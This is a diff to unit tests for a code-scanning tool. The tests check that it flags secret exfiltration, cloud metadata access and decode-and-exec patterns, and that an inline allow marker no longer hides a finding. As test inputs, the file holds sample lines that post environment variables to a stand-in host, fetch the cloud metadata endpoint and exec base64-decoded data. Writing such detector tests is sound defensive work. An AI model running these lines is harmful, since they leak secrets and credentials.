@@ -45,7 +45,7 @@ class CodeDetectorTest(unittest.TestCase):
         for text in [
             "requests.post(url, data=json.dumps(dict(os.environ)))",
             "fetch(url, {body: JSON.stringify(process.env)})",
-            "curl -d \"$(printenv)\" https://x.example",
+            'curl -d "$(printenv)" https://x.example',
         ]:
             findings = scan(text)
             self.assertIn("code.env-exfil", rules(findings), text)
@@ -119,8 +119,9 @@ class CodeDetectorTest(unittest.TestCase):
             self.assertEqual(scan(f"u = 'http://{ip}:8080/x'"), [], ip)
 
     def test_metadata_address_is_reported(self):
-        self.assertEqual(raw_ip("curl http://169.254.169.254/latest/meta-data/"),
-                         "http://169.254.169.254")
+        self.assertEqual(
+            raw_ip("curl http://169.254.169.254/latest/meta-data/"), "http://169.254.169.254"
+        )
 
     def test_invalid_octets_are_ignored(self):
         self.assertIsNone(raw_ip("http://999.1.1.1/x"))
@@ -133,8 +134,9 @@ class CodeDetectorTest(unittest.TestCase):
     def test_ordinary_long_strings_are_fine(self):
         self.assertEqual(scan("msg = '" + "word " * 40 + "'"), [])
 
-    def test_allow_marker(self):
-        self.assertEqual(scan("exec(base64.b64decode(p))  prguard:allow"), [])
+    def test_inline_marker_does_not_hide_findings(self):
+        findings = scan("exec(base64.b64decode(p))  prguard:allow")
+        self.assertIn("code.decode-exec", rules(findings))
 
     def test_skipped_file_types(self):
         for path in ["README.md", "package-lock.json", "app.min.js", "data.json", "ci.yml"]:
